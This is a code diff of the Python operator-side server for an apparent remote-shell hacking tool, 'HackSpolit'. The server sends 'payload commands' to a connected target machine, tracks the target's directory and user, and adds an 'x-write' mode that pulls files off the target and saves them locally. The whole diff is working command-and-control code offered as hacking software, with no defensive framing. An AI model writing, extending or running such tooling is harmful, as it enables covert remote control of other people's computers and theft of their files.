@@ -1,33 +1,26 @@
-from .TCPParent import TCPParent
+"Server Side Script"
+from .TCPParent import *
+from .Constants import *
 from colorama import Fore, init
 from typing import Literal
 import socket
 import json
 import sys
+import os
 init(autoreset=True)
 
-
-def generalPrint(symbol: str, heading: str, message: str):
-    return f"""{Fore.WHITE}[{symbol}] {Fore.LIGHTGREEN_EX}{heading}
-{Fore.CYAN}
-{message}\n
-"""
-
-
-SYSTEMCOMMAND = ['echo', 'clear', 'cls', 'clean', 'help', 'target endpoint']
+__all__ = ['TCPServer']
 
 
 class TCPServer(TCPParent):
-    def __init__(self, IP: str, PORT: int) -> None:
+    def __init__(self, IP: str, PORT: int | str) -> None:
         super().__init__(IP, PORT)
-        self.__IP: str = self.__getVars("__IP")
-        self.__PORT: int = self.__getVars("__PORT")
+        self.__IP: str = IP
+        self.__PORT: int = int(PORT)
         self.__socket: socket.socket = self.__getVars("__socket")
         self.__currentDir = "~"
         self.__hostname = ''
         self.__username = ''
-        self.__programName = 'HackSpolit'
-        self.__chunkSize = 1024
 
     def listen(self) -> None:
         try:
@@ -58,7 +51,6 @@ class TCPServer(TCPParent):
             self.__printErrorAndExit(
                 f"Cannot connect to the Host '{self.__IP}:{self.__PORT}'. Host Refused to Connect",
                 "ConnectionRefusedError",
-                f"""    -> {address[0]}:{address[1]}"""
             )
         except ConnectionAbortedError:
             self.__printErrorAndExit(
@@ -75,22 +67,23 @@ class TCPServer(TCPParent):
                 f"Cannot connect to the IP '{self.__IP}:{self.__PORT}'",
                 "ConnectionError"
             )
-        except Exception as e:
-            self.__printErrorAndExit(
-                f"{e}",
-                "Unhandled Error"
-            )
+        # except Exception as e:
+        #     self.__printErrorAndExit(
+        #         f"{e}",
+        #         "Unhandled Error"
+        #     )
 
-    def __handleCommand(self, client: socket.socket, address: tuple[str, int]):
+    def __handleCommand(self, client: socket.socket, address: tuple[str, int]) -> None:
         self.terminalClean("clear")
-        self.__styled_print(
+        self.styled_print(
             "Execute your Payload Commands (type 'Help' to see available commands).",
             message_type="internal"
         )
         print()
         try:
             while True:
-                input_string = self.__getTerminalString()
+                input_string = self.getTerminalString(
+                    self.__username, self.__hostname, self.__currentDir)
                 command = input(input_string)
                 if command.lower() in SYSTEMCOMMAND or command.lower().split(" ")[0] in SYSTEMCOMMAND:
                     returns = self.__handleSystemCommand(command, address)
@@ -102,11 +95,10 @@ class TCPServer(TCPParent):
                         print()
         except KeyboardInterrupt:
             self.close(client)
-            print(
-                f"\n\n{Fore.CYAN}{self.__programName} - Keep Thinking outside the Box, Keep Hacking.")
+            print(self.endingStatement)
             sys.exit(0)
 
-    def __handleSystemCommand(self, command: str, address: tuple[str, int]):
+    def __handleSystemCommand(self, command: str, address: tuple[str, int]) -> bool | None:
         if command.lower() == 'help':
             print(f"{Fore.CYAN}Help is not implemented yet!!")  # ! For now
 
@@ -125,38 +117,72 @@ class TCPServer(TCPParent):
 
         elif command.lower() == 'target endpoint':
             print()
-            sys.stdout.write(f"{Fore.CYAN}Target is Listening from \n{Fore.LIGHTCYAN_EX}    IP   -> {address[0]}\n    PORT -> {address[1]}\n")
+            sys.stdout.write(
+                f"{Fore.CYAN}Target is Listening from \n{Fore.LIGHTCYAN_EX}    IP   -> {address[0]}\n    PORT -> {address[1]}\n")
         else:
             print("Command is not available for now.")
 
-    def __handleClientCommand(self, client: socket.socket, command: str):
+    def __handleClientCommand(self, client: socket.socket, command: str) -> bool | None:
         if len(command) > 0:
             if command.lower().strip() == 'pwd':
                 command = 'cd'
-            self.__send(client, command)
+            if command.lower().strip().startswith('x-'):
+                if self.__handleModedCommand(client, command.lstrip().removeprefix('x-')):
+                    return
+
+            self.send(client, command)
             if command.lower() == 'exit':
                 self.close(client)
-                print(
-                    f"\n{Fore.CYAN}{self.__programName} - Keep Thinking outside the Box, Keep Hacking.")
+                print(self.endingStatement)
                 sys.exit(0)
 
-            response = self.__readData(client)
+            response = self.read(client)
             if response.strip() != '':
                 if command.lower().startswith("cd") and command.lower().strip() != 'cd':
+                    if response.strip().startswith("x-error"):
+                        print(response.removeprefix("x-error"))
+                        return
                     self.__currentDir = response
-                    print(f"Directory Changed to {response}")
                 else:
                     print(response)
+                    return True
         else:
             print(f"{Fore.CYAN}Empty command doesn't make sense.")
 
-    def __readData(self, client: socket.socket) -> str:
-        "TODO: Handle using HEADSIZE"
-        response = client.recv(self.__chunkSize)
-        return response.decode('utf-8')
+    def __handleModedCommand(self, client: socket.socket, command: str) -> bool:
+        try:
+            query, command = command.split(" ")
+        except ValueError:
+            self.styled_print(
+                "Moded Command should have space after `Mod` specifier", "ValueError", space=2)
+            return True
+        if query in MODED_COMMAND:
+            if query == 'write':
+                WRITE_MODES = ['w', 'w+', 'r+', 'wb', 'wb+', 'rb', 'rb+', 'x']
+                filename = input("Filename? ")
+                rwmode = input("File opening mode? (r+) ").lower()
+                if rwmode == '':
+                    rwmode = 'r+'
 
-    def terminalClean(self, mode: Literal['clean', 'clear']) -> None:
-        return super().terminalClean(mode)
+                if not rwmode in WRITE_MODES:
+                    self.styled_print(
+                        f"Valid write mode is not provided. Defaulting to 'r+'.\n{WRITE_MODES}", "Invalid Write Mode", "error")
+                    rwmode = 'r+'
+
+                self.send(client, command)
+                response = self.read(client, decode=not 'b' in rwmode)
+
+                try:
+                    with open(filename, rwmode) as file:
+                        file.write(response)
+                except FileNotFoundError:
+                    self.styled_print(
+                        f"File {filename} is not found.", "FilenotFoundError", "error")
+                except PermissionError:
+                    self.styled_print(
+                        f"Write to the file is not permitted", "Permission Error", "error")
+                return True
+        return False
 
     def close(self, client: socket.socket) -> None:
         try:
@@ -165,19 +191,10 @@ class TCPServer(TCPParent):
         except OSError:
             ...
 
-    def __send(self, client: socket, string: str, printSuccess: bool = False) -> bool:
-        return self.__getVars("__send")(client, string, printSuccess)
-
     def __getVars(self, var_name: str, parentID: str = "_TCPParent") -> str:
         return getattr(self, f"{parentID}{var_name}")
 
-    def __getTerminalString(self):
-        return self.__getVars("__getTerminalString")(self.__username, self.__hostname, self.__programName, self.__currentDir)
-
-    def __printErrorAndExit(self, message: str, heading: str | None = None):
-        self.__styled_print(message, heading, "error")
+    def __printErrorAndExit(self, message: str, heading: str | None = None) -> None:
+        self.styled_print(message, heading, "error")
         self.__socket.close()
         sys.exit(1)
-
-    def __styled_print(self, message: str, heading: str | None = None, message_type: Literal['internal', 'info', 'okay', 'error'] = 'internal'):
-        self.__getVars("__styled_print")(message, heading, message_type)
